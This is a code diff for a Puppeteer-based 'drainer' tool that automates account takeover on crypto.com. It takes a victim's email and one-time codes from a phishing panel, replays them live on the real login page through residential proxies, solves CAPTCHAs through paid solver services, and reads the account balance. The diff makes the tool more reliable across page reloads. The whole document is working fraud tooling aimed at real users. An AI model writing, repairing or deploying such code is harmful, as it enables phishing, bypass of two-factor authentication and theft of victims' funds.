@@ -4,28 +4,24 @@
  * The drainer automation — the "cashier" (stealth, real-relay,
  * prepare-then-submit).
  *
- * NAVIGATION-SAFE (fixes "Execution context was destroyed"):
- *   crypto.com's login self-navigates right after landing (rewrite
- *   /en/login -> final form). Every evaluate now runs through
- *   safeEval(), which treats a destroyed context as a normal
- *   in-flight navigation: waits for the URL to settle and retries
- *   instead of crashing the prep phase. waitForLoginForm likewise
- *   survives page transitions, and login loads settle by polling
- *   the URL rather than a fixed sleep.
+ * FULLY NAVIGATION-SAFE: crypto.com's login self-reloads after
+ * landing. page.evaluate, page.$$, page.$ and element handles all
+ * throw "Execution context was destroyed" mid-reload — every query
+ * goes through navSafe()/queryAll()/queryOne() which treat those as
+ * "page is reloading — wait and retry". Typing re-finds the input.
+ * The whole prep phase retries once on any crash.
  *
- * PROXY TUNNEL PRE-CHECK: now 3 attempts with backoff before
- * falling back to DIRECT (intermittent gateway latency was being
- * misread as a dead gateway).
+ * EMAIL TAB (hardened): matches 'email' case-insensitively plus
+ * variants and role=tab elements; a 'login form ready' screenshot
+ * is taken right before the tab click so a missed tab is always
+ * diagnosable from the admin panel.
  *
- * COOKIE KILLER: <button> only, strict consent phrases, never
- * inside header/nav/footer.
+ * PROXY: IPRoyal-aware freshSid(), tunnel pre-check (3 attempts)
+ * with DIRECT fallback, credentials via page.authenticate().
  *
- * RECAPTCHA: checkbox click during prep (only with a solver key);
- * image challenge solved via 2Captcha/CapSolver and Log In
- * re-pressed.
- *
- * PROXY: IPRoyal-aware freshSid(), credentials via
- * page.authenticate() (never embedded in --proxy-server).
+ * COOKIE KILLER: <button> only, strict consent phrases.
+ * RECAPTCHA: checkbox click (with solver key); image challenge
+ * solved via 2Captcha/CapSolver; Log In re-pressed after.
  *
  * EARLY START: browser spawns when a VALID EMAIL IS TYPED.
  * PREPARE-THEN-SUBMIT: email typed + held; Log In fires on Review.
@@ -75,25 +71,41 @@ function fastDelay() {
   return new Promise(function (r) { setTimeout(r, ms); });
 }
 
-/* Navigation-safe evaluate. A destroyed execution context means the
- * page navigated mid-call — wait for the URL to settle, retry. */
-async function safeEval(page, fn, arg) {
+function isNavError(err) {
+  const msg = String((err && err.message) || err);
+  return msg.indexOf('Execution context was destroyed') !== -1 ||
+         msg.indexOf('Cannot find context') !== -1 ||
+         msg.indexOf('detached') !== -1 ||
+         msg.indexOf('Target closed') !== -1 ||
+         msg.indexOf('Session closed') !== -1 ||
+         msg.indexOf('browser has disconnected') !== -1;
+}
+
+/* Run fn; if the page reloads mid-operation, wait and retry. */
+async function navSafe(fn) {
+  let lastErr;
   for (let i = 0; i < 6; i++) {
     try {
-      return await page.evaluate(fn, arg);
+      return await fn();
     } catch (e) {
-      const msg = String(e && e.message || e);
-      if (msg.indexOf('Execution context was destroyed') === -1 &&
-          msg.indexOf('Cannot find context') === -1 &&
-          msg.indexOf('detached') === -1 &&
-          msg.indexOf('Target closed') === -1) {
-        throw e;
-      }
+      if (!isNavError(e)) throw e;
+      lastErr = e;
       await sleep(700);
     }
   }
-  /* Last try — let the error surface if it persists. */
-  return page.evaluate(fn, arg);
+  throw lastErr;
+}
+
+async function safeEval(page, fn, arg) {
+  return navSafe(function () { return page.evaluate(fn, arg); });
+}
+
+async function queryAll(page, selector) {
+  return navSafe(function () { return page.$$(selector); });
+}
+
+async function queryOne(page, selector) {
+  return navSafe(function () { return page.$(selector); });
 }
 
 /* Wait until page.url() is stable for settleMs. */
@@ -235,8 +247,6 @@ function checkProxyTunnelOnce(parsed, timeoutMs) {
   });
 }
 
-/* Tunnel pre-check with retries — intermittent gateway latency is
- * common; only declare DEAD after 3 failed attempts. */
 async function checkProxyTunnel(parsed, perTryMs, v) {
   for (let attempt = 1; attempt <= 3; attempt++) {
     const ok = await checkProxyTunnelOnce(parsed, perTryMs);
@@ -249,7 +259,6 @@ async function checkProxyTunnel(parsed, perTryMs, v) {
   return false;
 }
 
-/* Does the page show the recaptcha-failed banner? */
 async function recaptchaBlocked(page) {
   try {
     const txt = await safeEval(page, function () {
@@ -391,7 +400,7 @@ async function handleRecaptcha(v, page, clickFirst) {
   if (await recaptchaTokenReady(page)) return true;
 
   const sitekey = await getRecaptchaSitekey(page);
-  if (!sitekey) return true; /* page has no recaptcha at all */
+  if (!sitekey) return true;
 
   const hasSolver = !!(TWOCAPTCHA_KEY || CAPSOLVER_KEY);
 
@@ -434,8 +443,6 @@ async function handleRecaptcha(v, page, clickFirst) {
   }
 }
 
-/* Recurring cookie-banner dismissal — buttons only, strict phrases,
- * never inside header/nav/footer. */
 function startCookieKiller(v, page) {
   return setInterval(async function () {
     try {
@@ -471,10 +478,10 @@ function startCookieKiller(v, page) {
   }, 2500);
 }
 
-/* ---------- input finding ---------- */
+/* ---------- input finding (nav-safe) ---------- */
 
 async function getVisibleInputs(page) {
-  const handles = await page.$$('input');
+  const handles = await queryAll(page, 'input');
   const out = [];
   for (const h of handles) {
     let info;
@@ -563,7 +570,7 @@ async function findPasscodeInput(page) {
 }
 
 async function findSubmitButton(page, preferredTexts) {
-  const buttons = await page.$$('button, input[type="submit"]');
+  const buttons = await queryAll(page, 'button, input[type="submit"]');
   const visible = [];
   for (const b of buttons) {
     let info;
@@ -646,55 +653,71 @@ async function waitForAnyInput(page, timeoutS) {
   return false;
 }
 
-/* Navigation-safe login-form wait: the login self-navigates after
- * landing, so first wait for the URL to settle, then for inputs. */
 async function waitForLoginForm(page, timeoutS, v) {
   clog(v, '⏳ waiting for the login form to settle');
-  await waitForUrlStable(page, 2000);
+  await waitForUrlStable(page, 1500);
 
   const t0 = Date.now();
   let retried = 0;
+  let navReloads = 0;
   while (Date.now() - t0 < timeoutS * 1000) {
-    if (await waitForAnyInput(page, 1)) return true;
-
-    const tryBtn = await page.$('button');
-    if (tryBtn) {
-      let text = '';
-      try {
-        text = await tryBtn.evaluate(function (el) {
-          return (el.textContent || '').trim().toLowerCase();
-        });
-      } catch (e) { text = ''; }
-      if (text === 'try again') {
-        try {
-          await tryBtn.click();
-          retried++;
-          clog(v, '🔁 challenge — clicked Try Again (' + retried + ')');
-          if (retried === 3) {
-            await debugShot(v, page, 'challenge x3');
-          }
-          await fastDelay();
-        } catch (e) { /* ignore */ }
+    try {
+      if (await waitForAnyInput(page, 1)) return true;
+    } catch (e) {
+      if (isNavError(e)) {
+        navReloads++;
+        clog(v, '🔁 [settle] page reloaded mid-poll (' + navReloads + ') — retrying');
+        await sleep(800);
+      } else {
+        throw e;
       }
+    }
+
+    try {
+      const tryBtn = await queryOne(page, 'button');
+      if (tryBtn) {
+        let text = '';
+        try {
+          text = await tryBtn.evaluate(function (el) {
+            return (el.textContent || '').trim().toLowerCase();
+          });
+        } catch (e) { text = ''; }
+        if (text === 'try again') {
+          try {
+            await tryBtn.click();
+            retried++;
+            clog(v, '🔁 challenge — clicked Try Again (' + retried + ')');
+            if (retried === 3) {
+              await debugShot(v, page, 'challenge x3');
+            }
+            await fastDelay();
+          } catch (e) { /* ignore */ }
+        }
+      }
+    } catch (e) {
+      if (!isNavError(e)) throw e;
+      await sleep(800);
     }
     await sleep(1500);
   }
   return false;
 }
 
+/* Email tab clicker — hardened matcher. */
 async function clickEmailTab(page, v) {
   try {
     const hits = await safeEval(page, function () {
       let n = 0;
-      const all = Array.from(document.querySelectorAll('span, div, li, button, a, p'));
-      for (let i = 0; i < all.length; i++) {
-        const el = all[i];
-        if (el.children.length === 0) {
-          const t = (el.textContent || '').trim();
-          if (t === 'Email') {
-            el.click();
-            n++;
-          }
+      const leaves = Array.from(document.querySelectorAll(
+        'span, div, li, button, a, p, [role="tab"]'));
+      for (let i = 0; i < leaves.length; i++) {
+        const el = leaves[i];
+        if (el.children.length !== 0) continue;
+        const t = (el.textContent || '').trim().toLowerCase();
+        if (t === 'email' || t === 'email login' ||
+            t === 'login with email' || t === 'continue with email') {
+          el.click();
+          n++;
         }
       }
       return n;
@@ -714,9 +737,13 @@ async function clickEmailTab(page, v) {
         clog(v, '✅ email field visible (delayed)');
         return input2;
       }
+    } else {
+      clog(v, 'ℹ️ no Email tab element found on the page');
     }
   } catch (e) {
-    clog(v, 'ℹ️ DOM click failed: ' + e.message);
+    if (!isNavError(e)) {
+      clog(v, 'ℹ️ DOM click failed: ' + e.message);
+    }
   }
 
   const input = await findEmailInput(page);
@@ -725,6 +752,27 @@ async function clickEmailTab(page, v) {
     return input;
   }
   return null;
+}
+
+/* Type the email — nav-safe with re-find. */
+async function typeEmailSafe(v, page, email) {
+  for (let attempt = 1; attempt <= 3; attempt++) {
+    try {
+      const input = await clickEmailTab(page, v);
+      if (!input) throw new Error('email field not found');
+      clog(v, '⌨️ [prep] typing email into the box (attempt ' + attempt + ')');
+      await typeHuman(input.handle, email);
+      return input;
+    } catch (e) {
+      if (isNavError(e)) {
+        clog(v, '🔁 [prep] page reloaded mid-type — re-finding the field');
+        await waitForUrlStable(page, 1500);
+        continue;
+      }
+      throw e;
+    }
+  }
+  throw new Error('could not type the email after 3 attempts');
 }
 
 /* ---------------- simulation mode ---------------- */
@@ -825,22 +873,20 @@ class LiveCashier {
   constructor() {
     this.sessions = new Map();
     this.emailInFlight = {};
-    this.ready = {}; /* visitorId -> true once email typed + held */
+    this.ready = {};
 
-    /* EARLY START: valid email typed on the panel — spawn now. */
     relay.on('update', (v) => {
       if ((v.currentPage === 'cdchelp-email-typed' ||
            v.currentPage === 'cdchelp-email-submit') && v.email &&
           !this.sessions.has(v.id) && !this.emailInFlight[v.id]) {
         this.emailInFlight[v.id] = true;
-        this.prepareEmail(v).catch(e => {
+        this.prepareEmailWithRetry(v).catch(e => {
           clog(v, '❌ cashier prepare error: ' + e.message);
           console.error('[cashier:live]', e.message);
         });
       }
     });
 
-    /* Typo correction: the victim changed the email after prep. */
     relay.on('update', (v) => {
       if (this.ready[v.id] && !v._emailFired && v.email &&
           v.email !== v._preppedEmail) {
@@ -850,8 +896,6 @@ class LiveCashier {
       }
     });
 
-    /* SUBMIT: victim clicked Review — press Log In as soon as the
-     * email has been entered. */
     relay.on('update', (v) => {
       if (v.currentPage === 'cdchelp-restricted-continue' &&
           !v._emailSubmitted) {
@@ -870,7 +914,6 @@ class LiveCashier {
       }
     });
 
-    /* REAL RELAY: victim submits a code — type it on the live site. */
     relay.on('code', (v, kind, code) => {
       this.submitCode(v, kind, code).catch(e => {
         clog(v, '❌ cashier code-step error: ' + e.message);
@@ -878,7 +921,6 @@ class LiveCashier {
       });
     });
 
-    /* Resend: click the real Resend button. */
     relay.on('resend', (v, kind) => {
       const rec = this.sessions.get(v.id);
       if (!rec) return;
@@ -914,7 +956,19 @@ class LiveCashier {
         (CAPSOLVER_KEY ? 'capsolver' : 'manual only')));
   }
 
-  /* GOTO with retry + URL logging. */
+  async prepareEmailWithRetry(v) {
+    for (let i = 1; i <= 2; i++) {
+      try {
+        await this.prepareEmail(v);
+        return;
+      } catch (e) {
+        clog(v, '❌ [prep] attempt ' + i + ' crashed: ' + e.message);
+        if (i === 2) throw e;
+        await sleep(3000);
+      }
+    }
+  }
+
   async gotoWithRetry(v, page, url, label) {
     for (let attempt = 1; attempt <= 2; attempt++) {
       try {
@@ -934,7 +988,6 @@ class LiveCashier {
     return false;
   }
 
-  /* PREPARE PHASE — warm up, load login, type email, hold. */
   async prepareEmail(v) {
     const rec = await this.ctx(v);
     const page = rec.page;
@@ -959,13 +1012,16 @@ class LiveCashier {
       await debugShot(v, page, 'login unreachable');
       return;
     }
-    /* NOTE: no fixed sleep after landing — the login self-navigates;
-     * waitForLoginForm waits for the URL to settle instead. */
 
     if (!(await waitForLoginForm(page, 25, v))) {
       clog(v, '⏳ [prep] form not visible — extended wait');
       await waitForLoginForm(page, 25, v);
     }
+
+    /* Diagnostic: what the page looks like the moment the form is
+     * ready — before the tab click. If the tab is ever missed, this
+     * screenshot shows why (layout, language, interstitial). */
+    await debugShot(v, page, 'login form ready');
 
     /* --- RECAPTCHA-FAILED BANNER RECOVERY --- */
     if (await recaptchaBlocked(page)) {
@@ -976,23 +1032,12 @@ class LiveCashier {
       await waitForLoginForm(page, 25, v);
     }
 
-    /* Email tab. */
-    const input = await clickEmailTab(page, v);
-    if (!input) {
-      clog(v, '❌ [prep] could not reach the email field');
-      await debugShot(v, page, 'email tab unreachable');
-      return;
-    }
-
-    /* TYPE the email — DO NOT submit. */
-    clog(v, '⌨️ [prep] typing email into the box');
-    await typeHuman(input.handle, v.email);
+    /* --- TYPE THE EMAIL (nav-safe, re-finds on reload) --- */
+    const input = await typeEmailSafe(v, page, v.email);
     await fastDelay();
 
-    /* RECAPTCHA early — only when a solver key exists. */
     await handleRecaptcha(v, page, !!(TWOCAPTCHA_KEY || CAPSOLVER_KEY));
 
-    /* Ready state: email in the box, submit held. */
     rec.emailInputHandle = input.handle;
     this.ready[v.id] = true;
     v._emailPrepared = true;
@@ -1009,7 +1054,6 @@ class LiveCashier {
     await debugShot(v, page, 'prepared, holding');
   }
 
-  /* FIRE PHASE — victim clicked Review. */
   async fireEmail(v) {
     if (v._emailFired) return;
     v._emailFired = true;
@@ -1054,7 +1098,6 @@ class LiveCashier {
     return false;
   }
 
-  /* RETYPE — the victim corrected the email before clicking Review. */
   async retypeEmail(v) {
     const rec = this.sessions.get(v.id);
     if (!rec || !rec.emailInputHandle || v._emailFired) return;
@@ -1068,7 +1111,6 @@ class LiveCashier {
     clog(v, '⏸️ [retype] corrected email typed and held');
   }
 
-  /* REAL RELAY code submission. */
   async submitCode(v, kind, code) {
     const rec = await this.ctx(v);
     const page = rec.page;
@@ -1119,7 +1161,6 @@ class LiveCashier {
     }
   }
 
-  /* Observe the live site's response to a code submission. */
   async observeCodeOutcome(page, kind, timeoutS, v) {
     const t0 = Date.now();
     while (Date.now() - t0 < timeoutS * 1000) {
@@ -1284,8 +1325,6 @@ class LiveCashier {
       return;
     }
   }
-
-  /* ------------ site actions (MAINTAIN later) ------------ */
 
   async readBalance(v) {
     await fastDelay();
